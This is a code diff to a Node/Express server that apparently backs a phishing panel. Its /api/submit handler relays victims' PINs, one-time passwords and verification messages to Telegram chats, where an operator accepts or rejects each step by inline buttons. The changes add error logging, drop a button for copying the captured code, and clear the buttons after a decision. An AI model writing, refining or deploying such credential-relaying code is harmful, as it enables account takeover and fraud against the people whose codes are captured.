@@ -32,27 +32,22 @@ async function callTelegram(method, body) {
     headers: { "Content-Type": "application/json" },
     body: JSON.stringify(body),
   });
-  return res.json();
+  const data = await res.json();
+  if (!data.ok) {
+    console.error(`Telegram ${method} failed:`, data);
+  }
+  return data;
 }
 
-async function sendApprovalCard(sessionId, step, htmlText, copyPayload = null) {
-  const keyboard = [];
-
-  if (copyPayload) {
-    keyboard.push([
-      {
-        text: "📋 Copy Code",
-        copy_text: { text: String(copyPayload).slice(0, 256) },
-      },
-    ]);
-  }
-
-  keyboard.push([
-    { text: "✅ Accept", callback_data: `accept:${sessionId}:${step}` },
-    { text: "❌ Reject", callback_data: `reject:${sessionId}:${step}` },
-  ]);
-
-  const replyMarkup = { inline_keyboard: keyboard };
+async function sendApprovalCard(sessionId, step, htmlText) {
+  const replyMarkup = {
+    inline_keyboard: [
+      [
+        { text: "✅ Accept", callback_data: `accept:${sessionId}:${step}` },
+        { text: "❌ Reject", callback_data: `reject:${sessionId}:${step}` },
+      ],
+    ],
+  };
 
   for (const chatId of CHAT_IDS) {
     await callTelegram("sendMessage", {
@@ -104,7 +99,7 @@ app.post("/api/submit", async (req, res) => {
       `🔐 <code>${escapeHtml(pin || "")}</code>\n` +
       `💬 <code>${escapeHtml(verificationMessage || "")}</code>`;
 
-    await sendApprovalCard(sessionId, step, htmlCard, verificationMessage || "");
+    await sendApprovalCard(sessionId, step, htmlCard);
     return res.json({ ok: true, sessionId, step, status: "pending" });
   }
 
@@ -126,7 +121,7 @@ app.post("/api/submit", async (req, res) => {
       .split("\n")
       .map((line) => escapeHtml(line))
       .join("\n");
-    await sendApprovalCard(sessionId, step, htmlCard, step === "otp_verification" ? otp : null);
+    await sendApprovalCard(sessionId, step, htmlCard);
   } else {
     for (const chatId of CHAT_IDS) {
       await callTelegram("sendMessage", {
@@ -179,6 +174,7 @@ app.post("/telegram/webhook", async (req, res) => {
         message_id: callback.message.message_id,
         text: `${escapeHtml(currentText)}\n\n<b>${label}</b>`,
         parse_mode: "HTML",
+        reply_markup: { inline_keyboard: [] },
       });
     }
   }
